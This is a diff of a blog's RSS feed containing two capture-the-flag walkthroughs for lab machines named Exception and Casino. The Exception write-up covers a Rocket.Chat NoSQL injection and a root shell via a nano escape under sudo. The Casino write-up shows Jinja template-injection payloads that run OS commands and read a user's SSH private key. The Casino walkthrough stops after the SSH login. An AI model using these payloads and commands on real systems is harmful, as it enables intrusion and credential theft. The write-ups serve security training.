@@ -1,98 +1,570 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Docker on Null Blog</title>
     <link>https://nvru.github.io/tags/docker/</link>
     <description>Recent content in Docker on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Mon, 17 Aug 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/docker/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Mon, 17 Aug 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/docker/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Exception - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/exception/</link>
       <pubDate>Mon, 17 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/exception/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Medium&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.82.89&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.0.25.103&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the exposed attack surface, obtain initial access, and escalate privileges to root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.0.25.103 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open  http    Apache httpd 2.4.58
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3000/tcp open  http    Rocket.Chat
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed three exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Exception machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>Difficulty:</strong> <code>Medium</code></li>
+<li><strong>OS:</strong> <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.200.82.89</code></li>
+<li><strong>Target IP:</strong> <code>10.0.25.103</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify the exposed attack surface, obtain initial access, and escalate privileges to root.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.0.25.103 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
+</span></span><span style="display:flex;"><span>80/tcp   open  http    Apache httpd 2.4.58
+</span></span><span style="display:flex;"><span>3000/tcp open  http    Rocket.Chat
+</span></span></code></pre></div><p>The scan revealed three exposed services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 9.6p1</td>
+			</tr>
+			<tr>
+					<td>80</td>
+					<td>HTTP</td>
+					<td>Apache 2.4.58</td>
+			</tr>
+			<tr>
+					<td>3000</td>
+					<td>HTTP</td>
+					<td>Rocket.Chat</td>
+			</tr>
+	</tbody>
+</table>
+<p>The web services appeared to be the primary attack surface.</p>
+<hr>
+<h3 id="http-port-80">HTTP (Port 80)</h3>
+<p>Browsing the web server displayed a simple AI prompt page.</p>
+<p><img alt="Homepage" loading="lazy" src="/images/hsm/exception/http_80.png"></p>
+<p>The <code>robots.txt</code> file contained no useful information.</p>
+<p><img alt="robots.txt" loading="lazy" src="/images/hsm/exception/robots_80.png"></p>
+<p>I also performed directory brute forcing.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>gobuster dir <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-u http://10.0.25.103 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-w /opt/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-big.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-x html,php,xml,js,bak,txt
+</span></span></code></pre></div><p>No interesting directories or files were discovered, so I moved on to the service running on port <strong>3000</strong>.</p>
+<hr>
+<h3 id="http-port-3000">HTTP (Port 3000)</h3>
+<p>Port <strong>3000</strong> was running a <strong>Rocket.Chat</strong> instance.</p>
+<p><img alt="Rocket.Chat" loading="lazy" src="/images/hsm/exception/rocket_app.png"></p>
+<p>I found the project on GitHub to better understand the application.</p>
+<ul>
+<li><a href="https://github.com/RocketChat/Rocket.Chat">https://github.com/RocketChat/Rocket.Chat</a></li>
+</ul>
+<p>Registration was enabled, allowing me to create an account and log in.</p>
+<p><img alt="Login" loading="lazy" src="/images/hsm/exception/login.png"></p>
+<p>While browsing the application I discovered the administrator email address.</p>
+<p><img alt="Admin Email" loading="lazy" src="/images/hsm/exception/admin_email.png"></p>
+<p>After searching for known vulnerabilities affecting Rocket.Chat, I found a NoSQL Injection vulnerability capable of leading to remote code execution.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://www.sonarsource.com/blog/nosql-injections-in-rocket-chat/">https://www.sonarsource.com/blog/nosql-injections-in-rocket-chat/</a></li>
+</ul>
+<p>Exploiting the vulnerability successfully provided a reverse shell as the <strong>rocketchat</strong> user.</p>
+<p><img alt="Reverse Shell" loading="lazy" src="/images/hsm/exception/rev_shell.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Initial access was obtained as the <strong>rocketchat</strong> user through the Rocket.Chat NoSQL Injection vulnerability.</p>
+<hr>
+<h2 id="post-exploitation">Post-Exploitation</h2>
+<p>After obtaining a shell I performed local enumeration.</p>
+<p>There was nothing particularly interesting inside the Rocket.Chat user&rsquo;s home directory.</p>
+<p>The system did not have <strong>sudo</strong> installed, which was unusual.</p>
+<p>Checking the network configuration revealed the familiar Docker subnet.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hostname -I
+</span></span></code></pre></div><p><img alt="Docker Network" loading="lazy" src="/images/hsm/exception/sudo_hostname.png"></p>
+<p>To confirm my suspicion I inspected the root filesystem.</p>
+<p>The presence of <code>.dockerenv</code> confirmed the application was running inside a Docker container.</p>
+<p>While enumerating the filesystem I also discovered a file named <code>Backup_db.txt</code>.</p>
+<p><img alt="Backup File" loading="lazy" src="/images/hsm/exception/dockerenv_backupdb.png"></p>
+<p>Inspecting the file revealed credentials for the user <strong>Ron</strong>.</p>
+<p><img alt="Credentials" loading="lazy" src="/images/hsm/exception/backup_creds.png"></p>
+<p>Using the recovered credentials over SSH successfully provided access to the host.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh Ron@10.0.25.103
+</span></span></code></pre></div><p><img alt="SSH" loading="lazy" src="/images/hsm/exception/ssh_Ron.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<p>Checking sudo permissions revealed an interesting entry.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>Ron could execute the following command as root without a password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/opt/log_inspector/check_log --clean
+</span></span></code></pre></div><p><img alt="Sudo Permissions" loading="lazy" src="/images/hsm/exception/Ron_sudo.png"></p>
+<p>I inspected the binary.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>file /opt/log_inspector/check_log
+</span></span></code></pre></div><p>The binary was not stripped.</p>
+<p><img alt="Binary Information" loading="lazy" src="/images/hsm/exception/not_stripped.png"></p>
+<p>Running <code>strings</code> revealed that the program executed several common utilities including <code>cat</code>, <code>wc</code>, and <code>nano</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>strings /opt/log_inspector/check_log
+</span></span></code></pre></div><p><img alt="Strings" loading="lazy" src="/images/hsm/exception/strings_progr.png"></p>
+<p>Executing the allowed command confirmed that it simply launched <strong>nano</strong> with root privileges.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /opt/log_inspector/check_log --clean
+</span></span></code></pre></div><p><img alt="Nano" loading="lazy" src="/images/hsm/exception/open_nanao.png"></p>
+<p>Since Nano was running as root, escaping to a shell was straightforward.</p>
+<p>Press <strong>Ctrl+T</strong> and execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>reset ; /bin/bash 1&gt;&amp;<span style="color:#ae81ff">0</span> 2&gt;&amp;<span style="color:#ae81ff">0</span>
+</span></span></code></pre></div><p>A root shell was obtained successfully.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hsm/exception/exploit_nanao.png"></p>
+<hr>
+<h2 id="root">Root</h2>
+<p>I verified the obtained privileges.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span><span style="display:flex;"><span>whoami
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>uid=0(root) gid=0(root) groups=0(root)
+</span></span></code></pre></div><p><img alt="Root" loading="lazy" src="/images/hsm/exception/root.png"></p>
+<p>The machine was successfully compromised.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Ron:AtentiouSenoU
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>f27d79d10bd6de94d76004bb3ad3663a
+</span></span></code></pre></div><h3 id="root-1">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>9443f7f474d5270c2e104bb1002118d523
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Port Scan
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Web Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Rocket.Chat Discovery
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>NoSQL Injection (Rocket.Chat)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Remote Code Execution
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Docker Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sensitive Data Exposure (Backup_db.txt)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>SSH Access (Ron)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Misconfigured sudo Rule
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Root Nano Shell Escape
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Root
+</span></span></code></pre></div><hr>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://github.com/RocketChat/Rocket.Chat">Rocket.Chat GitHub</a></li>
+<li><a href="https://www.sonarsource.com/blog/nosql-injections-in-rocket-chat/">SonarSource – NoSQL Injections in Rocket.Chat</a></li>
+<li><a href="https://gtfobins.github.io/gtfobins/nano/">GTFOBins – Nano</a></li>
+</ul>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Casino - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/casino/</link>
       <pubDate>Sat, 15 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/casino/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Medium&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.81.246&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.0.31.196&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the exposed attack surface, obtain initial access, and escalate privileges to root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.0.31.196 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open  http    Werkzeug/3.1.8 Python/3.10.18
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;2222/tcp open  ssh     OpenSSH 8.4p1 Debian
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed three exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Casino machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>Difficulty:</strong> <code>Medium</code></li>
+<li><strong>OS:</strong> <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.200.81.246</code></li>
+<li><strong>Target IP:</strong> <code>10.0.31.196</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify the exposed attack surface, obtain initial access, and escalate privileges to root.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.0.31.196 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
+</span></span><span style="display:flex;"><span>80/tcp   open  http    Werkzeug/3.1.8 Python/3.10.18
+</span></span><span style="display:flex;"><span>2222/tcp open  ssh     OpenSSH 8.4p1 Debian
+</span></span></code></pre></div><p>The scan revealed three exposed services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 9.6p1</td>
+			</tr>
+			<tr>
+					<td>80</td>
+					<td>HTTP</td>
+					<td>Werkzeug 3.1.8 (Python 3.10.18)</td>
+			</tr>
+			<tr>
+					<td>2222</td>
+					<td>SSH</td>
+					<td>OpenSSH 8.4p1</td>
+			</tr>
+	</tbody>
+</table>
+<p>The HTTP service appeared to be the primary attack surface, so I began enumerating the web application.</p>
+<hr>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<h4 id="resort-portal">Resort Portal</h4>
+<p>Browsing to port <strong>80</strong> presented a resort guest portal asking for room details to connect to the hotel network.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Please enter your room details to connect to the resort fiber network and access guest services.
+</span></span></code></pre></div><p><img alt="Homepage" loading="lazy" src="/images/hsm/casino/http.png"></p>
+<p>Inspecting the page source revealed a minimized JavaScript file.</p>
+<p><img alt="app.min.js" loading="lazy" src="/images/hsm/casino/app_min_js.png"></p>
+<p>A common trick is to check for source maps. Appending <code>.map</code> to the filename exposed the original source.</p>
+<p><img alt="Source Map" loading="lazy" src="/images/hsm/casino/app_min_js_map.png"></p>
+<p>Inside the source map I found the original file:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>src/api/roomVerification.js
+</span></span></code></pre></div><p><img alt="roomVerification.js" loading="lazy" src="/images/hsm/casino/roomverf_js.png"></p>
+<p>The JavaScript disclosed an API endpoint responsible for verifying room information.</p>
+<p><img alt="API Path" loading="lazy" src="/images/hsm/casino/found_api_path.png"></p>
+<p>Requesting the endpoint returned information about every occupied room.</p>
+<p><img alt="API Response" loading="lazy" src="/images/hsm/casino/curl_api.png"></p>
+<p>One of the returned entries was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  &#34;checkout&#34;: &#34;2026-08-19&#34;,
+</span></span><span style="display:flex;"><span>  &#34;guest_name&#34;: &#34;Lewis&#34;,
+</span></span><span style="display:flex;"><span>  &#34;id&#34;: 29,
+</span></span><span style="display:flex;"><span>  &#34;room_number&#34;: 232,
+</span></span><span style="display:flex;"><span>  &#34;status&#34;: &#34;occupied&#34;,
+</span></span><span style="display:flex;"><span>  &#34;tier&#34;: &#34;VIP Premium&#34;
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p>Using one of the exposed room records successfully authenticated me to the application.</p>
+<p><img alt="Logged in as Lewis" loading="lazy" src="/images/hsm/casino/log_as_lewis.png"></p>
+<hr>
+<h4 id="profile-page">Profile Page</h4>
+<p>After authentication only two features were available:</p>
+<ul>
+<li>Profile</li>
+<li>Logout</li>
+</ul>
+<p>The profile page allowed modification of the <strong>Preferred Display Name / Nickname</strong>.</p>
+<p><img alt="Profile Page" loading="lazy" src="/images/hsm/casino/profile_page.png"></p>
+<p>Since the value was reflected back to the application, I tested for Server-Side Template Injection.</p>
+<p>My first payload was the classic arithmetic test:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span><span style="color:#ae81ff">7</span><span style="color:#f92672">*</span><span style="color:#ae81ff">7</span><span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The expression evaluated successfully.</p>
+<p><img alt="SSTI Test" loading="lazy" src="/images/hsm/casino/fam_paylod.png"></p>
+<hr>
+<h4 id="identifying-the-template-engine">Identifying the Template Engine</h4>
+<p><img alt="Template Engine" loading="lazy" src="/images/hsm/casino/checking_engine.png"></p>
+<p>To identify the template engine I used the following payload:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span><span style="color:#ae81ff">7</span><span style="color:#f92672">*</span><span style="color:#e6db74">&#39;7&#39;</span><span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The response confirmed the application was using <strong>Twig/Jinja-style</strong> template rendering.</p>
+<p><img alt="Detect Twig" loading="lazy" src="/images/hsm/casino/twig.png"></p>
+<p>This meant arbitrary Python object traversal was possible.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="ssti-remote-code-execution">SSTI Remote Code Execution</h3>
+<p>Using the SSTI vulnerability, I executed operating system commands directly from the template.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;id&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p>The command executed successfully.</p>
+<p><img alt="Command Execution" loading="lazy" src="/images/hsm/casino/id.png"></p>
+<p>I then checked which utilities were available.</p>
+<p>Finding <strong>curl</strong>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;which curl&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p><img alt="curl" loading="lazy" src="/images/hsm/casino/found_curl.png"></p>
+<p>Finding <strong>bash</strong>:</p>
+<p><img alt="bash" loading="lazy" src="/images/hsm/casino/found_bash.png"></p>
+<p>Enumerating local users:</p>
+<p><img alt="Users" loading="lazy" src="/images/hsm/casino/usrs.png"></p>
+<p>The filesystem layout strongly suggested the application was running inside a Docker container.</p>
+<p><img alt="Docker" loading="lazy" src="/images/hsm/casino/docker_env.png"></p>
+<p>The user <strong>george</strong> possessed an SSH private key while <strong>david</strong> did not, so I read George&rsquo;s key through the SSTI vulnerability.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-jinja" data-lang="jinja"><span style="display:flex;"><span><span style="color:#75715e">{{</span> request.application.__globals__.__builtins__.__import__<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;os&#39;</span><span style="color:#f92672">)</span>.popen<span style="color:#f92672">(</span><span style="color:#e6db74">&#39;cat /home/george/.ssh/id_rsa&#39;</span><span style="color:#f92672">)</span>.read<span style="color:#f92672">()</span> <span style="color:#75715e">}}</span>
+</span></span></code></pre></div><p><img alt="George SSH Key" loading="lazy" src="/images/hsm/casino/ssh_key_george.png"></p>
+<p>The recovered key did not authenticate on port <strong>22</strong>, but it successfully logged into the SSH service listening on <strong>2222</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh -i id_rsa george@10.0.31.196 -p <span style="color:#ae81ff">2222</span>
+</span></span></code></pre></div><p><img alt="SSH George" loading="lazy" src="/images/hsm/casino/ssh_george.png"></p>
